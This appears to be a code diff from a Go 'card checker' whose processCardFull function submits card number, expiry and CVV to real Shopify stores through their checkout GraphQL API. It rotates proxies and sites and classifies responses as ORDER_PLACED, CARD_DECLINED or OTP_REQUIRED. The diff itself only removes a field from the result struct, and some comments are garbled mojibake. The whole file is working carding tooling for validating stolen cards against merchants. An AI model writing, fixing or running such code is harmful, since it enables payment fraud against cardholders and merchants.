@@ -1619,14 +1494,14 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
         }
 
         if strings.Contains(strings.ToLower(checkoutFinalURL), "login") {
-                return CheckResult{false, "Site requires login!", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Site requires login!", gateway, totalPrice, currency}
         }
         // Shopify shows this error page when the checkout session cannot be established.
         // Retryable — will pick a fresh site on next attempt.
         if strings.Contains(strings.ToLower(text), "we couldn't complete your") ||
                 strings.Contains(strings.ToLower(text), "we couldn't complete") ||
                 strings.Contains(strings.ToLower(text), "we could not complete") {
-                return CheckResult{false, "Checkout: We couldn't complete", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Checkout: We couldn't complete", gateway, totalPrice, currency}
         }
 
         // ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ Extract session token from header first, then HTML fallbacks ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬
@@ -1783,7 +1658,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
         }
 
         if sst == "" {
-                return CheckResult{false, "Failed to get session token", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Failed to get session token", gateway, totalPrice, currency}
         }
 
         // Build checkout-specific headers
@@ -1930,7 +1805,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                 _, respText, err = doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, proposalBody)
                 if err != nil {
                         if i == 1 {
-                                return CheckResult{false, "Proposal request failed: " + err.Error(), gateway, totalPrice, currency, ""}
+                                return CheckResult{false, "Proposal request failed: " + err.Error(), gateway, totalPrice, currency}
                         }
                         time.Sleep(time.Second)
                         continue
@@ -1945,15 +1820,15 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
         }
 
         if isCaptchaRequired(respText) {
-                return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency}
         }
         if respText == "" {
-                return CheckResult{false, "Empty response (Proposal shipping)", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Empty response (Proposal shipping)", gateway, totalPrice, currency}
         }
 
         var propResp map[string]interface{}
         if err := json.Unmarshal([]byte(respText), &propResp); err != nil {
-                return CheckResult{false, "Invalid JSON from Proposal: " + err.Error(), gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Invalid JSON from Proposal: " + err.Error(), gateway, totalPrice, currency}
         }
         if errs, ok := propResp["errors"]; ok {
                 errList, _ := errs.([]interface{})
@@ -1963,26 +1838,26 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                 msgs = append(msgs, fmt.Sprintf("%v", em["message"]))
                         }
                 }
-                return CheckResult{false, "GraphQL Error: " + strings.Join(msgs, "; "), gateway, totalPrice, currency, ""}
+                return CheckResult{false, "GraphQL Error: " + strings.Join(msgs, "; "), gateway, totalPrice, currency}
         }
 
         // Parse result
         data := navMap(propResp, "data", "session", "negotiate")
         if data == nil {
-                return CheckResult{false, "No negotiate in response", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "No negotiate in response", gateway, totalPrice, currency}
         }
         result := navMap(data, "result")
         if result == nil {
-                return CheckResult{false, "No result in negotiate", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "No result in negotiate", gateway, totalPrice, currency}
         }
         resultType := fmt.Sprintf("%v", result["__typename"])
         switch resultType {
         case "CheckpointDenied":
-                return CheckResult{false, "Checkpoint Denied", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Checkpoint Denied", gateway, totalPrice, currency}
         case "Throttled":
-                return CheckResult{false, "Throttled", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Throttled", gateway, totalPrice, currency}
         case "NegotiationResultFailed":
-                return CheckResult{false, "Negotiation failed", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Negotiation failed", gateway, totalPrice, currency}
         }
 
         if newQT := fmt.Sprintf("%v", result["queueToken"]); newQT != "" && newQT != "<nil>" {
@@ -1999,7 +1874,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 
         sellerProp := navMap(result, "sellerProposal")
         if sellerProp == nil {
-                return CheckResult{false, "Seller proposal null", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Seller proposal null", gateway, totalPrice, currency}
         }
         if tfv := fmt.Sprintf("%v", sellerProp["transformerFingerprintV2"]); tfv != "" && tfv != "<nil>" {
                 proposalVars["transformerFingerprintV2"] = tfv
@@ -2064,7 +1939,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                 gateway = fallbackGW
         }
         if paymentIdentifier == "" {
-                return CheckResult{false, "No payment method available", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "No payment method available", gateway, totalPrice, currency}
         }
 
         // Extract delivery + tax + shipping amounts
@@ -2554,7 +2429,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                 }
                 log.Printf("[VAULT] *** FINAL FAIL *** site=%s proxy=%q err=%v → msg=%q",
                         parseHostname(ourl), proxyMasked, vaultErr, errMsg)
-                return CheckResult{false, errMsg, gateway, totalPrice, currency, ""}
+                return CheckResult{false, errMsg, gateway, totalPrice, currency}
         }
         log.Printf("[VAULT] *** SUCCESS *** site=%s proxy=%q token_prefix=%s", parseHostname(ourl), proxyMasked, token[:min(len(token), 12)])
 
@@ -2697,22 +2572,22 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 
         _, submitText, err := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, submitBody)
         if err != nil {
-                return CheckResult{false, "Submit error: " + err.Error(), gateway, totalPrice, currency, ""}
+                return CheckResult{false, "Submit error: " + err.Error(), gateway, totalPrice, currency}
         }
 
         if isCaptchaRequired(submitText) {
-                return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency}
         }
 
         // ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ Parse submit response ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬
         var submitResp map[string]interface{}
         if json.Unmarshal([]byte(submitText), &submitResp) != nil {
-                return CheckResult{false, extractCleanResponse(submitText), gateway, totalPrice, currency, ""}
+                return CheckResult{false, extractCleanResponse(submitText), gateway, totalPrice, currency}
         }
 
         submitResult := navMap(submitResp, "data", "submitForCompletion")
         if submitResult == nil {
-                return CheckResult{false, extractCleanResponse(submitText), gateway, totalPrice, currency, ""}
+                return CheckResult{false, extractCleanResponse(submitText), gateway, totalPrice, currency}
         }
 
         typeName := fmt.Sprintf("%v", submitResult["__typename"])
@@ -2728,7 +2603,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                 receiptRaw := navMap(submitResult, "receipt")
                 if receiptRaw == nil || len(receiptRaw) == 0 {
                         // Python: "if not receipt: return False, 'No receipt in submit response'"
-                        return CheckResult{false, "SubmitSuccess but no receipt", gateway, totalPrice, currency, ""}
+                        return CheckResult{false, "SubmitSuccess but no receipt", gateway, totalPrice, currency}
                 }
 
                 recTypeName := fmt.Sprintf("%v", receiptRaw["__typename"])
@@ -2743,13 +2618,13 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                         }
                                 }
                         }
-                        return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency, ""}
+                        return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
                 }
 
                 // Need to poll - get receipt ID
                 receiptID := fmt.Sprintf("%v", receiptRaw["id"])
                 if receiptID == "" || receiptID == "<nil>" {
-                        return CheckResult{false, "No receipt ID", gateway, totalPrice, currency, ""}
+                        return CheckResult{false, "No receipt ID", gateway, totalPrice, currency}
                 }
 
                 // Poll up to 4 times, 1s initial sleep (matches Python)
@@ -2764,7 +2639,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                         _, pollText, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "PollForReceipt"}, gqlHeaders, pollBodyMap)
                         lastPollText = pollText
                         if isCaptchaRequired(pollText) {
-                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency, ""}
+                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
                         }
                         var pollResp map[string]interface{}
                         if json.Unmarshal([]byte(pollText), &pollResp) != nil {
@@ -2792,7 +2667,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                 }
                                         }
                                 }
-                                return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency, ""}
+                                return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
                         case "FailedReceipt":
                                 // Python returns True (charged=true) for FailedReceipt - bank DID respond
                                 if pe := navMap(rec, "processingError"); pe != nil {
@@ -2801,20 +2676,20 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                 code := fmt.Sprintf("%v", pe["code"])
                                         msg := fmt.Sprintf("%v", pe["messageUntranslated"])
                                                                                         if (code == "GENERIC_ERROR" || code == "PAYMENT_FAILED" || code == "<nil>" || code == "") && msg != "" && msg != "<nil>" {
-                                                                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(msg)), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(msg)), gateway, totalPrice, currency}
                                                                                 }
                                                                                 if code != "" && code != "<nil>" {
-                                                                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency}
                                                                                 }
                                                                         }
                                                                         code := fmt.Sprintf("%v", pe["code"])
                                                                         if code != "" && code != "<nil>" {
-                                                                                return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency, ""}
+                                                                                return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency}
                                                                         }
                                                                 }
-                                                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency, ""}
+                                                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
                                                         case "ActionRequiredReceipt":
-                                                                return CheckResult{true, "OTP_REQUIRED", gateway, totalPrice, currency, ""}
+                                                                return CheckResult{true, "OTP_REQUIRED", gateway, totalPrice, currency}
                                                         case "ProcessingReceipt", "WaitingReceipt":
                                                                 time.Sleep(1 * time.Second)
                                                                 continue
@@ -2826,41 +2701,41 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 
                 // After poll loop - mirror Python's last-resort logic exactly
                 if isCaptchaRequired(lastPollText) {
-                        return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency, ""}
+                        return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
                 }
                 if strings.Contains(lastPollText, "WaitingReceipt") {
-                        return CheckResult{false, "Change Proxy or Site", gateway, totalPrice, currency, ""}
+                        return CheckResult{false, "Change Proxy or Site", gateway, totalPrice, currency}
                 }
                 if strings.Contains(lastPollText, "shopify_payments") {
-                        return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency, ""}
+                        return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
                 }
                 // JSON parse fallback (Python: res_json -> processingError.code)
                 var lastPollJ map[string]interface{}
                 if json.Unmarshal([]byte(lastPollText), &lastPollJ) == nil {
                         if peCode := navMap(lastPollJ, "data", "receipt", "processingError"); peCode != nil {
                                 if c := fmt.Sprintf("%v", peCode["code"]); c != "" && c != "<nil>" {
-                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(c)), gateway, totalPrice, currency, ""}
+                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(c)), gateway, totalPrice, currency}
                                 }
                         }
                         // Python: if "shopify_payments" in str(res_json) -> ORDER_PLACED
                         // Python: elif result -> True, result  (already handled above)
                         // Python: else -> True, "MISMATCHED_BILL"
-                        return CheckResult{true, "MISMATCHED_BILL", gateway, totalPrice, currency, ""}
+                        return CheckResult{true, "MISMATCHED_BILL", gateway, totalPrice, currency}
                 }
                 // Raw text fallbacks matching Python's final if/elif chain
                 lastLower := strings.ToLower(lastPollText)
                 rawCode := extractBetween(lastPollText, `{"code":"`, `"`)
                 if strings.Contains(lastLower, "actionreq") || strings.Contains(lastLower, "action_required") {
-                        return CheckResult{true, "OTP_REQUIRED", gateway, totalPrice, currency, ""}
+                        return CheckResult{true, "OTP_REQUIRED", gateway, totalPrice, currency}
                 } else if strings.Contains(lastLower, "processedreceipt") {
-                        return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency, ""}
+                        return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
                 } else if strings.Contains(lastLower, "failedreceipt") || strings.Contains(lastLower, "declined") {
                         if rawCode != "" {
-                                return CheckResult{true, sanitizeMsg(extractCleanResponse(rawCode)), gateway, totalPrice, currency, ""}
+                                return CheckResult{true, sanitizeMsg(extractCleanResponse(rawCode)), gateway, totalPrice, currency}
                         }
-                        return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency, ""}
+                        return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
                 }
-                return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency}
 
         case "SubmitFailed":
                 reason := fmt.Sprintf("%v", submitResult["reason"])
@@ -2887,7 +2762,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                 }
                         }
                 }
-                return CheckResult{false, extractCleanResponse(reason), gateway, totalPrice, currency, ""}
+                return CheckResult{false, extractCleanResponse(reason), gateway, totalPrice, currency}
 
         case "SubmitRejected":
                 errs := navSlice(submitResult, "errors")
@@ -2998,7 +2873,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                         if t2 == "SubmitSuccess" || t2 == "SubmitAlreadyAccepted" || t2 == "SubmittedForCompletion" || t2 == "SubmitSuccessWithReceipt" {
                                                                 return evalRetrySubmit(sr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
                                                         } else if t2 == "SubmitFailed" {
-                                                                return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", sr["reason"])), gateway, totalPrice, currency, ""}
+                                                                return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", sr["reason"])), gateway, totalPrice, currency}
                                                         } else if t2 == "SubmitRejected" {
                                                                 errs2 := navSlice(sr, "errors")
                                                                         if len(errs2) > 0 {
@@ -3006,16 +2881,16 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                                                         c2 := fmt.Sprintf("%v", em2["code"])
                                                                                         lm2 := fmt.Sprintf("%v", em2["localizedMessage"])
                                                                                         if c2 != "" && c2 != "<nil>" {
-                                                                                                return CheckResult{false, extractCleanResponse(c2), gateway, totalPrice, currency, ""}
+                                                                                                return CheckResult{false, extractCleanResponse(c2), gateway, totalPrice, currency}
                                                                                         }
-                                                                                        return CheckResult{false, extractCleanResponse(lm2), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{false, extractCleanResponse(lm2), gateway, totalPrice, currency}
                                                                                 }
                                                                         }
                                                                 }
                                                         }
                                                 }
                                         }
-                                        return CheckResult{false, "DELIVERY_OPTIONS_CHANGED", gateway, totalPrice, currency, ""}
+                                        return CheckResult{false, "DELIVERY_OPTIONS_CHANGED", gateway, totalPrice, currency}
                                 }
 
                                 // Physical: re-propose shipping â†’ get fresh handle â†’ re-propose delivery â†’ re-submit
@@ -3147,7 +3022,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                 if ft == "SubmitSuccess" || ft == "SubmitAlreadyAccepted" || ft == "SubmittedForCompletion" || ft == "SubmitSuccessWithReceipt" {
                                                         return evalRetrySubmit(fsr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
                                                 } else if ft == "SubmitFailed" {
-                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", fsr["reason"])), gateway, totalPrice, currency, ""}
+                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", fsr["reason"])), gateway, totalPrice, currency}
                                                 } else if ft == "SubmitRejected" {
                                                         ferrs := navSlice(fsr, "errors")
                                                                 if len(ferrs) > 0 {
@@ -3155,16 +3030,16 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                                                 fc := fmt.Sprintf("%v", fem["code"])
                                                                                 flm := fmt.Sprintf("%v", fem["localizedMessage"])
                                                                                 if fc != "" && fc != "<nil>" {
-                                                                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(fc)), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(fc)), gateway, totalPrice, currency}
                                                                                 }
-                                                                                return CheckResult{false, sanitizeMsg(extractCleanResponse(flm)), gateway, totalPrice, currency, ""}
+                                                                                return CheckResult{false, sanitizeMsg(extractCleanResponse(flm)), gateway, totalPrice, currency}
                                                                         }
                                                                 }
                                                         }
                                                 }
                                         }
                                 }
-                                return CheckResult{false, "DELIVERY_OPTIONS_CHANGED", gateway, totalPrice, currency, ""}
+                                return CheckResult{false, "DELIVERY_OPTIONS_CHANGED", gateway, totalPrice, currency}
                         }
 
                         // â”€â”€ Retry 2: price mismatch / order total changed â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
@@ -3206,7 +3081,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                         }
                                                         return evalRetrySubmit(psr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
                                                 } else if pt2 == "SubmitFailed" {
-                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", psr["reason"])), gateway, totalPrice, currency, ""}
+                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", psr["reason"])), gateway, totalPrice, currency}
                                                 } else if pt2 == "SubmitRejected" {
                                                         perrs := navSlice(psr, "errors")
                                                                 if len(perrs) > 0 {
@@ -3214,16 +3089,16 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                                                 pc := fmt.Sprintf("%v", pem["code"])
                                                                                 plm := fmt.Sprintf("%v", pem["localizedMessage"])
                                                                                 if pc != "" && pc != "<nil>" {
-                                                                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(pc)), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(pc)), gateway, totalPrice, currency}
                                                                                 }
-                                                                                return CheckResult{false, sanitizeMsg(extractCleanResponse(plm)), gateway, totalPrice, currency, ""}
+                                                                                return CheckResult{false, sanitizeMsg(extractCleanResponse(plm)), gateway, totalPrice, currency}
                                                                         }
                                                                 }
                                                         }
                                                 }
                                         }
                                 }
-                                return CheckResult{false, "ORDER_TOTAL_CHANGED", gateway, totalPrice, currency, ""}
+                                return CheckResult{false, "ORDER_TOTAL_CHANGED", gateway, totalPrice, currency}
                         }
 
                         // â”€â”€ Retry 3: delivery address mismatch â€” try US fallback address â”€â”€â”€â”€
@@ -3411,7 +3286,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                 if fbt == "SubmitSuccess" || fbt == "SubmitAlreadyAccepted" || fbt == "SubmittedForCompletion" || fbt == "SubmitSuccessWithReceipt" {
                                                         return evalRetrySubmit(fbr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
                                                 } else if fbt == "SubmitFailed" {
-                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", fbr["reason"])), gateway, totalPrice, currency, ""}
+                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", fbr["reason"])), gateway, totalPrice, currency}
                                                 } else if fbt == "SubmitRejected" {
                                                         fberrs := navSlice(fbr, "errors")
                                                                 if len(fberrs) > 0 {
